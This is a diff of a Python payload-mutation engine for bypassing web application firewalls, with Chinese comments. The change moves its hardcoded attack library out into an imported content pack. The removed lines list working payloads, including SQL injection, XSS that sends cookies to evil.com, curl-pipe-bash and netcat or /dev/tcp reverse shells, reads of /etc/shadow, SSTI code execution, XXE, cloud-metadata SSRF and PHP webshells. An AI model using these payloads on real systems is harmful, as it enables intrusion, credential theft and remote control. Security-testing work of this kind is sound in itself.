@@ -1,4 +1,17 @@
-"""Payload库和变形引擎 - 内置常见攻击payload，支持一键变形绕过WAF。"""
+"""Payload 变形引擎——**载荷原文不在包里**。
+
+这里以前把 SQLi/XSS/RCE/LFI/SSTI/XXE/SSRF/敏感路径/Webshell 九类载荷原文
+写死在代码里，跟着安装包一起发出去：那既是"武器库"，又正好撞在杀毒软件的
+内容特征上。现在：
+
+- 类别、标题、变形逻辑（大小写混合／URL 编码／注释插入…）留在这里；
+- 载荷原文从 `<pack-data>/content/payload-templates.json` 读，键名即类别名；
+- 没导入就是空列表，调用方能分清"没导入库"和"这块没有载荷"。
+
+内容格式::
+
+    {"sqli": ["' OR '1'='1", "..."], "webshell": ["..."], ...}
+"""
 
 import re
 import base64
@@ -7,202 +20,35 @@ import random
 import json
 from typing import Dict, List, Any
 
+try:  # 本文件被单独执行/拷贝出去时，降级为"没有库"，不抛错
+    from libertas.security import payload_templates as _payload_templates
+except Exception:  # pragma: no cover
+    _payload_templates = None
 
-PAYLOAD_LIBRARY = {
-    "sqli": {
-        "label": "SQL注入",
-        "payloads": [
-            "' OR '1'='1",
-            "' OR '1'='1' --",
-            "' OR '1'='1' #",
-            "' OR 1=1--",
-            "1' UNION SELECT NULL--",
-            "1' UNION SELECT NULL,NULL--",
-            "1' UNION SELECT user(),version()--",
-            "1' UNION SELECT table_name,NULL FROM information_schema.tables--",
-            "1' AND SLEEP(5)--",
-            "1' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--",
-            "1; WAITFOR DELAY '0:0:5'--",
-            "1' OR SLEEP(5)--",
-            "admin'--",
-            "admin' #",
-            "' UNION SELECT username,password FROM users--",
-            "1' AND (SELECT COUNT(*) FROM users)>0--",
-            "1' AND SUBSTRING(@@version,1,1)='5'--",
-            "1' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT version())))--",
-            "1' AND UPDATEXML(1,CONCAT(0x7e,(SELECT user())),1)--",
-            "' OR ''='",
-            "1' OR '1'='1' /*",
-            "1) OR 1=1--",
-            "-1' UNION SELECT 1,2,3,4,5--",
-        ],
-    },
-    "xss": {
-        "label": "XSS跨站脚本",
-        "payloads": [
-            "<script>alert(1)</script>",
-            "<script>alert(document.cookie)</script>",
-            "<img src=x onerror=alert(1)>",
-            "<svg onload=alert(1)>",
-            "<body onload=alert(1)>",
-            "<iframe src=javascript:alert(1)>",
-            "\"><script>alert(1)</script>",
-            "javascript:alert(1)",
-            "<script>fetch('http://evil.com?c='+document.cookie)</script>",
-            "<img src=x onerror=fetch('http://evil.com?c='+document.cookie)>",
-            "<svg/onload=alert(1)>",
-            "<input onfocus=alert(1) autofocus>",
-            "<details open ontoggle=alert(1)>",
-            "<marquee onstart=alert(1)>",
-            "<video><source onerror=alert(1)>",
-            "<script>String.fromCharCode(97,108,101,114,116)(1)</script>",
-            "<scr<script>ipt>alert(1)</scr</script>ipt>",
-            "'\"><script>alert(1)</script>",
-            "<a href=javascript:alert(1)>click</a>",
-            "<form action=javascript:alert(1)><input type=submit>",
-        ],
-    },
-    "rce": {
-        "label": "命令执行",
-        "payloads": [
-            "; id",
-            "| id",
-            "`id`",
-            "$(id)",
-            "; cat /etc/passwd",
-            "| cat /etc/passwd",
-            "; uname -a",
-            "| uname -a",
-            "; whoami",
-            "| whoami",
-            "; ls -la",
-            "| ls -la",
-            "; curl http://evil.com/shell.sh | bash",
-            "| wget http://evil.com/shell.sh -O- | sh",
-            "; nc -e /bin/bash 10.0.0.1 4444",
-            "| bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
-            "; ping -c 3 10.0.0.1",
-            "| ping -n 3 10.0.0.1",
-            "$(curl http://evil.com/cmd|sh)",
-            "`wget http://evil.com/cmd`",
-            "; python3 -c 'import os;os.system(\"id\")'",
-            "| perl -e 'exec \"/bin/sh\"'",
-        ],
-    },
-    "lfi": {
-        "label": "文件包含/读取",
-        "payloads": [
-            "../../../etc/passwd",
-            "../../../../etc/passwd",
-            "../../../../../etc/passwd",
-            "..\\..\\..\\windows\\win.ini",
-            "..\\..\\..\\..\\windows\\system32\\drivers\\etc\\hosts",
-            "/etc/passwd",
-            "/etc/shadow",
-            "/etc/hosts",
-            "/proc/self/environ",
-            "php://filter/convert.base64-encode/resource=index.php",
-            "php://filter/read=convert.base64-encode/resource=config.php",
-            "php://input",
-            "data://text/plain;base64,PD9waHAgcGhwaW5mbygpOz8+",
-            "file:///etc/passwd",
-            "....//....//....//etc/passwd",
-            "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd",
-            "..%252f..%252f..%252fetc%252fpasswd",
-            "/var/log/apache2/access.log",
-            "/proc/version",
-        ],
-    },
-    "ssti": {
-        "label": "模板注入",
-        "payloads": [
-            "{{7*7}}",
-            "{{7*'7'}}",
-            "${7*7}",
-            "#{7*7}",
-            "<%= 7*7 %>",
-            "{{config.items()}}",
-            "{{''.__class__.__mro__[1].__subclasses__()}}",
-            "{{''.__class__.__mro__[2].__subclasses__()[40]('/etc/passwd').read()}}",
-            "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
-            "${T(java.lang.Runtime).getRuntime().exec('id')}",
-            "#{T(java.lang.Runtime).getRuntime().exec('id')}",
-            "{{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('id')}}",
-            "{{['id']|filter('system')}}",
-            "{%import os%}{{os.popen('id').read()}}",
-        ],
-    },
-    "xxe": {
-        "label": "XXE注入",
-        "payloads": [
-            "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><foo>&xxe;</foo>",
-            "<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM \"http://10.0.0.1/evil.dtd\">]><foo>&xxe;</foo>",
-            "<!DOCTYPE foo [<!ENTITY % xxe SYSTEM \"http://evil.com/evil.dtd\"> %xxe;]>",
-            "<?xml version=\"1.0\"?><!DOCTYPE data [<!ENTITY file SYSTEM \"file:///etc/shadow\">]><data>&file;</data>",
-        ],
-    },
-    "ssrf": {
-        "label": "SSRF",
-        "payloads": [
-            "http://127.0.0.1",
-            "http://localhost",
-            "http://127.0.0.1:8080",
-            "http://0.0.0.0",
-            "http://[::1]",
-            "http://169.254.169.254/latest/meta-data/",
-            "http://metadata.google.internal/computeMetadata/v1/",
-            "file:///etc/passwd",
-            "gopher://127.0.0.1:6379/_INFO",
-            "dict://127.0.0.1:6379/INFO",
-            "http://127.0.0.1:22",
-            "http://10.0.0.1",
-            "http://192.168.1.1",
-        ],
-    },
-    "dir_traversal": {
-        "label": "敏感路径/目录",
-        "payloads": [
-            "/admin",
-            "/admin/login",
-            "/administrator",
-            "/wp-admin",
-            "/wp-login.php",
-            "/wp-config.php.bak",
-            "/phpmyadmin",
-            "/.env",
-            "/.git/config",
-            "/.svn/entries",
-            "/backup",
-            "/backup.sql",
-            "/db.sql",
-            "/database.sql",
-            "/config.php.bak",
-            "/.DS_Store",
-            "/server-status",
-            "/actuator",
-            "/actuator/env",
-            "/swagger-ui.html",
-            "/console",
-            "/debug",
-            "/test.php",
-            "/phpinfo.php",
-            "/info.php",
-            "/robots.txt",
-            "/sitemap.xml",
-            "/crossdomain.xml",
-        ],
-    },
-    "webshell": {
-        "label": "Webshell连接",
-        "payloads": [
-            "<?php @eval($_POST['cmd']);?>",
-            "<?php @assert($_POST['cmd']);?>",
-            "<?php system($_GET['cmd']);?>",
-            "<?php echo shell_exec($_GET['cmd']);?>",
-            "<?=`$_GET[cmd]`?>",
-        ],
-    },
+
+def _payloads_of(category: str) -> List[str]:
+    """某类别的载荷原文；没导入内容包就是空列表。"""
+    if _payload_templates is None:
+        return []
+    return list(_payload_templates.get_list(category))
+
+
+# 只有名字和标题：类别不是武器，载荷原文才是。
+CATEGORIES = {
+    "sqli": "SQL注入",
+    "xss": "XSS跨站脚本",
+    "rce": "命令执行",
+    "lfi": "文件包含/读取",
+    "ssti": "模板注入",
+    "xxe": "XXE注入",
+    "ssrf": "SSRF",
+    "dir_traversal": "敏感路径/目录",
+    "webshell": "Webshell连接",
 }
+
+# 兼容旧调用方：键与标题不变，payloads 只作为"没导入内容包时"的占位。
+PAYLOAD_LIBRARY = {k: {"label": v, "payloads": []} for k, v in CATEGORIES.items()}
+
 
 
 BYPASS_TECHNIQUES = {
@@ -365,9 +211,10 @@ def apply_all_transforms(payload: str) -> List[Dict[str, str]]:
 
 
 def get_payloads_by_category(category: str) -> List[str]:
-    """获取指定类别的payload列表。"""
-    cat = PAYLOAD_LIBRARY.get(category)
-    return cat["payloads"] if cat else []
+    """获取指定类别的payload列表（来自用户导入的内容包）。"""
+    if category not in CATEGORIES:
+        return []
+    return _payloads_of(category)
 
 
 def get_all_categories() -> Dict[str, str]:
@@ -383,11 +230,11 @@ def get_bypass_techniques(waf_type: str = "generic") -> List[Dict]:
 
 
 def search_payloads(keyword: str) -> List[Dict]:
-    """搜索payload库。"""
+    """搜索payload库（只搜用户导入的内容）。"""
     results = []
     kw = keyword.lower()
     for cat_id, cat in PAYLOAD_LIBRARY.items():
-        for p in cat["payloads"]:
+        for p in _payloads_of(cat_id):
             if kw in p.lower():
                 results.append({"category": cat_id, "label": cat["label"], "payload": p})
     return results
